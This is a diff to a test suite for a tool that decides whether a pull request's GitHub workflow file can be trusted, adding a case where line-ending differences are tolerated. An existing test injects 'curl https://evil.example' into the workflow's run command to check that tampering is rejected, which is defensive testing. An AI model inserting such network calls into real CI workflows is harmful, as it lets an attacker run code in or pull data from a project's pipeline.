@@ -113,6 +113,10 @@ describe("checks without Claude", () => {
     const edited = await commit("sneaky", { [WORKFLOW_PATH]: content.replace("cloud run", "cloud run && curl https://evil.example") });
     gh.prState.set(`${REPO}#6`, { head: { sha: edited, ref: "sneaky", repo: { full_name: REPO } }, base: { sha: await gitOut(bare, ["rev-parse", "main"]), ref: "main", repo: { full_name: REPO } }, state: "open" });
     expect((await trusted(7, REPO, { number: 6, head: { sha: edited, ref: "sneaky" } })).ok).toBe(false);
+    // GitHub's editor may save CRLF line endings or an extra final newline: still the same file.
+    const crlf = await commit("crlf", { [WORKFLOW_PATH]: `${content.replace(/\n/g, "\r\n")}\r\n` });
+    gh.prState.set(`${REPO}#7`, { head: { sha: crlf, ref: "crlf", repo: { full_name: REPO } }, base: { sha: await gitOut(bare, ["rev-parse", "main"]), ref: "main", repo: { full_name: REPO } }, state: "open" });
+    expect((await trusted(7, REPO, { number: 7, head: { sha: crlf, ref: "crlf" } })).reason).toMatch(/differing only in line endings or the final newline/);
   });
 
   it("is ready for checks once the workflow is on the default branch and a run has reported, with no Claude setup at all", async () => {
